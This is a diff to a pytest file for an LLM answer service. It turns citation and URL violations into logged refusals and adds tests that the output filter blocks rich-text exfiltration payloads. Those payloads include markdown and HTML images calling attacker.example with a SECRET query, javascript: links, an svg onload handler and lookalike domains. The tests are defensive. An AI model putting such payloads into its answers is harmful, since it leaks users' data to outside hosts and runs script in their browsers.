@@ -204,11 +204,22 @@ async def test_chat_trace_persists_provider_usage_and_cost() -> None:
 
 @pytest.mark.asyncio
 async def test_llm_answer_rejects_unknown_citation_or_url() -> None:
+    # Behaviour change (Phase 1, P1-1/P2-2): these violations used to raise
+    # ProviderResponseError, which surfaced as HTTP 502 and skipped trace
+    # persistence. They are now fail-closed refusals: the unsafe answer is
+    # never returned, and the trace records the generated text and reason.
     invalid_citation = await _service(
         AnswerResult(answer="不受支持的回答", cited_chunk_ids=["missing"])
     )
-    with pytest.raises(ProviderResponseError, match="citations"):
-        await invalid_citation.answer("软件企业有哪些研发支持措施？")
+    answer = await invalid_citation.answer("软件企业有哪些研发支持措施？")
+    assert answer.refusal
+    assert answer.citations == ()
+    assert answer.refusal_reasons == ("model_citation_invalid",)
+    assert "不受支持的回答" not in answer.answer
+    trace = invalid_citation.repository.trace
+    assert trace is not None and trace.refusal
+    assert trace.evidence_decision_json["generated_answer"] == "不受支持的回答"
+    assert trace.evidence_decision_json["generated_cited_chunk_ids"] == ["missing"]
 
     invalid_url = await _service(
         AnswerResult(
@@ -216,8 +227,59 @@ async def test_llm_answer_rejects_unknown_citation_or_url() -> None:
             cited_chunk_ids=["chunk-1"],
         )
     )
-    with pytest.raises(ProviderResponseError, match="unknown URL"):
-        await invalid_url.answer("软件企业有哪些研发支持措施？")
+    answer = await invalid_url.answer("软件企业有哪些研发支持措施？")
+    assert answer.refusal
+    assert answer.refusal_reasons == ("unsafe_model_output",)
+    assert "untrusted.example" not in answer.answer
+    safety = invalid_url.repository.trace.evidence_decision_json["output_safety"]
+    assert safety["safe"] is False
+    assert safety["kinds"] == ["url_not_in_citations"]
+
+
+@pytest.mark.asyncio
+@pytest.mark.parametrize(
+    "payload",
+    [
+        # Protocol-relative image: the original regex only matched http(s)://.
+        "软件企业研发投入可以申请资金补助。![x](//attacker.example/p.png?d=SECRET)",
+        '软件企业研发投入可以申请资金补助。<img src="//attacker.example/p.png">',
+        "软件企业研发投入可以申请资金补助。<img src=//attacker.example/p.png>",
+        "软件企业研发投入可以申请资金补助。![x][r]\n\n[r]: //attacker.example/p.png",
+        "软件企业研发投入可以申请资金补助。[详情](javascript:alert(1))",
+        "软件企业研发投入可以申请资金补助。[详情](https://example.gov.attacker.example/x)",
+        "软件企业研发投入可以申请资金补助。<https://attacker.example/x>",
+        "软件企业研发投入可以申请资金补助。见 www.attacker.example/x",
+        "软件企业研发投入可以申请资金补助。<svg onload=alert(1)>",
+    ],
+)
+async def test_llm_answer_refuses_rich_text_exfiltration_payloads(payload: str) -> None:
+    service = await _service(AnswerResult(answer=payload, cited_chunk_ids=["chunk-1"]))
+
+    answer = await service.answer("软件企业有哪些研发支持措施？")
+
+    assert answer.refusal
+    assert answer.refusal_reasons == ("unsafe_model_output",)
+    assert "attacker" not in answer.answer
+    assert answer.citations == ()
+    trace = service.repository.trace
+    assert trace.evidence_decision_json["output_safety"]["safe"] is False
+
+
+@pytest.mark.asyncio
+async def test_llm_answer_may_repeat_its_cited_source_url() -> None:
+    service = await _service(
+        AnswerResult(
+            answer="软件企业研发投入可以申请资金补助（https://example.gov/policy）。",
+            cited_chunk_ids=["chunk-1"],
+        )
+    )
+
+    answer = await service.answer("软件企业有哪些研发支持措施？")
+
+    assert not answer.refusal
+    assert answer.refusal_reasons == ()
+    safety = service.repository.trace.evidence_decision_json["output_safety"]
+    assert safety == {"safe": True, "kinds": [], "violations": [], "policy": "output-safety-v1"}
 
 
 @pytest.mark.asyncio
